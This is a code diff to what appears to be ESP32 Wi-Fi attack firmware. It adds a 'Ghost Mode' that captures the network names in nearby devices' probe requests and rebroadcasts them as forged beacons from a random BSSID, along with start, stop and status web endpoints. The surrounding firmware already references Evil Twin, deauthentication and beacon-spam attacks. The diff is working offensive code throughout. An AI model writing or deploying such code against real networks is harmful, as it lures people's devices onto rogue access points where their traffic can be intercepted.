@@ -1526,6 +1526,22 @@ static void wifi_sniffer_cb(void *buf, wifi_promiscuous_pkt_type_t type) {
         return;
     }
     if (type != WIFI_PKT_MGMT) return;
+    /* Ghost Mode: probe request (subtype 0x04) */
+    if (subtype == 0x04 && s_ghost_on) {
+        int ie_off = 24;
+        int ie_end = (int)pkt->rx_ctrl.sig_len;
+        while (ie_off + 2 <= ie_end) {
+            uint8_t tag = p[ie_off];
+            uint8_t len = p[ie_off + 1];
+            if (ie_off + 2 + len > ie_end) break;
+            if (tag == 0 && len > 0 && len <= 32) {
+                ghost_record_ssid((const char *)(p + ie_off + 2), len);
+                break;
+            }
+            ie_off += 2 + len;
+        }
+        return;
+    }
     if (ftype != 0 || (subtype != 0x0C && subtype != 0x0A)) return; /* mgmt: deauth=0xC, disassoc=0xA */
 
     uint8_t *addr1 = p + 4, *addr2 = p + 10, *addr3 = p + 16;
@@ -4012,6 +4028,28 @@ static volatile int s_beacon_sent = 0;
 static volatile int s_beacon_last_err = 0;
 static uint16_t s_beacon_seq = 0;
 
+/* ---- Ghost Mode ---- */
+#define GHOST_MAX_SSIDS 16
+static char s_ghost_ssids[GHOST_MAX_SSIDS][33];
+static volatile int s_ghost_ssid_count = 0;
+static volatile bool s_ghost_on = false;
+static volatile int s_ghost_beacons_sent = 0;
+static volatile int s_ghost_probes_seen = 0;
+static volatile int s_ghost_last_err = 0;
+static uint8_t s_ghost_bssid[6];
+
+static void ghost_record_ssid(const char *ssid, int len) {
+    if (len <= 0 || len > 32) return;
+    s_ghost_probes_seen++;
+    for (int i = 0; i < s_ghost_ssid_count; i++) {
+        if ((int)strlen(s_ghost_ssids[i]) == len && memcmp(s_ghost_ssids[i], ssid, len) == 0) return;
+    }
+    if (s_ghost_ssid_count >= GHOST_MAX_SSIDS) return;
+    memcpy(s_ghost_ssids[s_ghost_ssid_count], ssid, len);
+    s_ghost_ssids[s_ghost_ssid_count][len] = 0;
+    s_ghost_ssid_count++;
+}
+
 static int build_beacon_frame(uint8_t *buf, const uint8_t *bssid, const char *ssid) {
     int pos = 0;
     buf[pos++] = 0x80; buf[pos++] = 0x00;
@@ -4118,6 +4156,7 @@ static void beacon_task(void *arg) {
 static esp_err_t cyber_beacon_start_handler(httpd_req_t *req) {
     if (!cyber_session_ok(req)) return require_session_api(req);
     if (s_et_active) return send_result(req, false, "Evil Twin active - stop it first");
+    if (s_ghost_on) return send_result(req, false, "Ghost Mode active - stop it first");
     char buf[512];
     read_body(req, buf, sizeof(buf));
     cJSON *j = cJSON_Parse(buf);
@@ -4178,6 +4217,80 @@ static esp_err_t cyber_beacon_status_handler(httpd_req_t *req) {
         cJSON_AddStringToObject(r, "ssids", list);
     }
     return send_json(req, r);
+}
+
+static void ghost_task(void *arg) {
+    (void)arg;
+    uint8_t frame[128];
+    for (int i = 0; i < 6; i++) s_ghost_bssid[i] = (uint8_t)(esp_random() & 0xff);
+    s_ghost_bssid[0] = (uint8_t)((s_ghost_bssid[0] & 0xfe) | 0x02);
+    int idx = 0;
+    while (s_ghost_on) {
+        int n = s_ghost_ssid_count;
+        if (n > 0) {
+            const char *ssid = s_ghost_ssids[idx % n];
+            int len = build_beacon_frame(frame, s_ghost_bssid, ssid);
+            esp_err_t e = esp_wifi_80211_tx(WIFI_IF_STA, frame, (uint16_t)len, true);
+            if (e == ESP_OK) { s_ghost_beacons_sent++; s_ghost_last_err = 0; }
+            else { s_ghost_last_err = (int)e; }
+            idx++;
+        }
+        vTaskDelay(pdMS_TO_TICKS(100));
+    }
+    s_ghost_on = false;
+    vTaskDelete(NULL);
+}
+
+static esp_err_t cyber_ghost_start_handler(httpd_req_t *req) {
+    if (!cyber_session_ok(req)) return require_session_api(req);
+    if (s_et_active) return send_result(req, false, "Evil Twin active - stop it first");
+    if (s_beacon_on) return send_result(req, false, "Beacon spam active - stop it first");
+    if (s_ghost_on) return send_result(req, true, NULL);
+    s_ghost_ssid_count = 0;
+    s_ghost_beacons_sent = 0;
+    s_ghost_probes_seen = 0;
+    s_ghost_last_err = 0;
+    s_ghost_on = true;
+    wifi_promiscuous_filter_t filt = { .filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT };
+    esp_wifi_set_promiscuous_filter(&filt);
+    esp_wifi_set_promiscuous_rx_cb(wifi_sniffer_cb);
+    esp_wifi_set_promiscuous(true);
+    if (xTaskCreate(ghost_task, "ghost", 3072, NULL, 4, NULL) != pdPASS) {
+        s_ghost_on = false;
+        return send_result(req, false, "task create failed");
+    }
+    return send_result(req, true, NULL);
+}
+
+static esp_err_t cyber_ghost_stop_handler(httpd_req_t *req) {
+    if (!cyber_session_ok(req)) return require_session_api(req);
+    s_ghost_on = false;
+    return send_result(req, true, NULL);
+}
+
+static esp_err_t cyber_ghost_status_handler(httpd_req_t *req) {
+    if (!cyber_session_ok(req)) return require_session_api(req);
+    cJSON *r = cJSON_CreateObject();
+    cJSON_AddBoolToObject(r, "running", s_ghost_on);
+    cJSON_AddNumberToObject(r, "probes_seen", s_ghost_probes_seen);
+    cJSON_AddNumberToObject(r, "beacons_sent", s_ghost_beacons_sent);
+    cJSON_AddNumberToObject(r, "ssid_count", s_ghost_ssid_count);
+    cJSON_AddNumberToObject(r, "err", s_ghost_last_err);
+    if (s_ghost_ssid_count > 0) {
+        char list[256]; size_t pos = 0;
+        for (int i = 0; i < s_ghost_ssid_count && pos < sizeof(list) - 40; i++) {
+            pos += snprintf(list + pos, sizeof(list) - pos, "%s|", s_ghost_ssids[i]);
+        }
+        if (pos > 0) list[pos - 1] = 0;
+        cJSON_AddStringToObject(r, "ssids", list);
+    }
+    char *s = cJSON_PrintUnformatted(r);
+    cJSON_Delete(r);
+    if (!s) return send_result(req, false, "oom");
+    httpd_resp_set_type(req, "application/json");
+    httpd_resp_sendstr(req, s);
+    free(s);
+    return ESP_OK;
 }
 
 /* ================= Evil Twin (verified) functions ================= */
@@ -4427,6 +4540,7 @@ static esp_err_t cyber_et_start_handler(httpd_req_t *req) {
     int channel = cJSON_IsNumber(ch) ? ch->valueint : 1;
     if (channel < 1 || channel > 14) channel = 1;
     if (s_et_active) { cJSON_Delete(j); return send_result(req, false, "Evil Twin already active"); }
+    if (s_ghost_on) { cJSON_Delete(j); return send_result(req, false, "Ghost Mode active - stop it first"); }
 
     s_beacon_on = false;
     s_deauth_attack_on = false;
@@ -5366,6 +5480,9 @@ static void start_webserver(void) {
         {.uri = "/api/cyber/beacon/start", .method = HTTP_POST, .handler = cyber_beacon_start_handler},
         {.uri = "/api/cyber/beacon/stop",  .method = HTTP_POST, .handler = cyber_beacon_stop_handler},
         {.uri = "/api/cyber/beacon/status",.method = HTTP_GET,  .handler = cyber_beacon_status_handler},
+        {.uri = "/api/cyber/ghost/start", .method = HTTP_POST, .handler = cyber_ghost_start_handler},
+        {.uri = "/api/cyber/ghost/stop",  .method = HTTP_POST, .handler = cyber_ghost_stop_handler},
+        {.uri = "/api/cyber/ghost/status",.method = HTTP_GET,  .handler = cyber_ghost_status_handler},
         {.uri = "/api/scan/start",     .method = HTTP_POST, .handler = scan_start_post_handler},
         {.uri = "/api/scan",           .method = HTTP_GET,  .handler = scan_get_handler},
         {.uri = "/api/deauth",         .method = HTTP_GET,  .handler = deauth_get_handler},
